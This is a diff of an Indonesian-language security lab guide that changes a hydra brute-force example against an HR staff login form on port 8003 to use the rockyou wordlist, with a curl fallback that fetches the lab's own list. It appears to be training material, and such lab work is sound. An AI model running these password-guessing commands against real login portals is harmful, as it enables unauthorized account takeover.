@@ -211,12 +211,12 @@ ffuf -u http://<IP-HOST>:8002/FUZZ -w wordlists/endpoints.txt -e .json,.bak,.old
 ### 3. Hydra (Lab 03)
 
 ```bash
-# Brute-force form HTTP POST portal staf HR (jalankan dari folder root repo,
-# tempat wordlists/passwords.txt berada)
-hydra -l hr.director -P wordlists/passwords.txt <IP-HOST> -s 8003 http-post-form \
+# Brute-force form HTTP POST portal staf HR dengan rockyou (password ada di
+# belasan percobaan pertama, jadi hydra perlu beberapa puluh attempt)
+hydra -l hr.director -P /usr/share/wordlists/rockyou.txt <IP-HOST> -s 8003 http-post-form \
   "/login:username=^USER^&password=^PASS^:Login gagal"
 
-# Belum punya wordlist di mesin Anda? Ambil dari target terlebih dahulu
+# Belum punya rockyou? Pakai wordlist bawaan lab dari target
 curl -O http://<IP-HOST>:8003/wordlists/passwords.txt
 hydra -l hr.director -P passwords.txt <IP-HOST> -s 8003 http-post-form \
   "/login:username=^USER^&password=^PASS^:Login gagal"
